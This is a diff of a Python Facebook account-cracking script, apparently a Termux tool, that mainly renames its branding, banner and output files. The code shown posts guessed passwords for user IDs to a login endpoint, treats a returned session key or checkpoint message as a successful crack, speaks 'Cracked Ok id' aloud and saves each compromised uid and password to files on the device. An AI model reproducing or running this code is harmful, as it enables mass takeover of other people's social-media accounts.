@@ -633,10 +633,10 @@ os.system('espeak -a 300 " Assalamu' 'olaikum"')
 os.system('espeak -a 300 " Your,   Real,  Name,"')
 
 # ✅ Main Function (Runs after successful login)
-os.system('espeak -a 300 "well,come to,FARHAN , tools"')
+os.system('espeak -a 300 "well,come to,ACS TANVIR , tools"')
 os.system('xdg-open https://chat.whatsapp.com/BpFVshrM15W9rBErPkKH8I?mode=r_c')
 logo = f"""
-\033[33;1m╔━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━╗                  
+\033[33;1m╔━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━╗              
                       
 ████████╗░█████╗░███╗░░██╗██╗░░░██╗██╗██████╗░
 ╚══██╔══╝██╔══██╗████╗░██║██║░░░██║██║██╔══██╗
@@ -646,7 +646,7 @@ logo = f"""
 ░░░╚═╝░░░╚═╝░░╚═╝╚═╝░░╚══╝░░░╚═╝░░░╚═╝╚═╝░░╚═╝                                                                                                                                                                                                                                                                                                                                           
 \033[0;92m╚━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━╝               \033[0;92m
 ╔━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━╗
-║\33[0;41m      [ WORKING WIFI AND MOBILE DATA ]       \033[0;92m║
+║\33[0;41m      [ CONTACT WIFI AND MOBILE DATA ]       \033[0;92m║
 ╚━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━╝
 \33[38;5;37m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
 \33[38;5;160m[\033[1;97mᯤ\33[38;5;160m] \033[1;97mDEVELOPER  \33[38;5;160m▶  \033[1;97mTANVIR AHMED 
@@ -943,12 +943,12 @@ def login3(uid):
             rp = requests.post(url,data=data,headers=head,allow_redirects=False,verify=True).json()
             if "session_key" in rp:            	
                 print(f'\r\r\r\r\r\33[38;5;37m[\x1b[38;5;46mASHIK\033[1;97m-\x1b[38;5;46mOK\33[38;5;37m] \x1b[38;5;46m{uid} \033[1;97m● \x1b[38;5;46m{pw}\033[1;97m');os.system('espeak -a 300 " Cracked Ok id,"')
-                open("/sdcard/TANVIR-M3-OLD-OK.txt","a").write(uid+"|"+pw+"\n")
+                open("/sdcard/FARHAN-M3-OLD-OK.txt","a").write(uid+"|"+pw+"\n")
                 cps.append(uid)
                 break
             elif "www.facebook.com" in rp['error']['message']:
                 print(f'\r\r\r\r\r\33[38;5;37m[\x1b[38;5;46mASHIK\033[1;97m-\x1b[38;5;46mOK\33[38;5;37m] \x1b[38;5;46m{uid} \033[1;97m● \x1b[38;5;46m{pw}\033[1;97m');os.system('espeak -a 300 " Cracked Ok id,"')
-                open("/sdcard/TANVIR-M3-OLD-OK.txt","a").write(uid+"|"+pw+"\n")
+                open("/sdcard/FARHAN-M3-OLD-OK.txt","a").write(uid+"|"+pw+"\n")
                 oks.append(uid)
                 break
             else:continue
@@ -1008,8 +1008,8 @@ def login4(uid):
                 cps.append(uid)
                 break
             elif "www.facebook.com" in rp['error']['message']:
-                print(f'\r\r\r\r\r\33[38;5;37m[\x1b[38;5;46mTANVIR\033[1;97m-\x1b[38;5;46mOK\33[38;5;37m] \x1b[38;5;46m{uid} \033[1;97m● \x1b[38;5;46m{pw}\033[1;97m');os.system('espeak -a 300 " Cracked Ok id,"')
-                open("/sdcard/TANVIR-M4-OLD-OK.txt","a").write(uid+"|"+pw+"\n")
+                print(f'\r\r\r\r\r\33[38;5;37m[\x1b[38;5;46mFARHAN\033[1;97m-\x1b[38;5;46mOK\33[38;5;37m] \x1b[38;5;46m{uid} \033[1;97m● \x1b[38;5;46m{pw}\033[1;97m');os.system('espeak -a 300 " Cracked Ok id,"')
+                open("/sdcard/FARHAN-M4-OLD-OK.txt","a").write(uid+"|"+pw+"\n")
                 oks.append(uid)
                 break
             else:continue
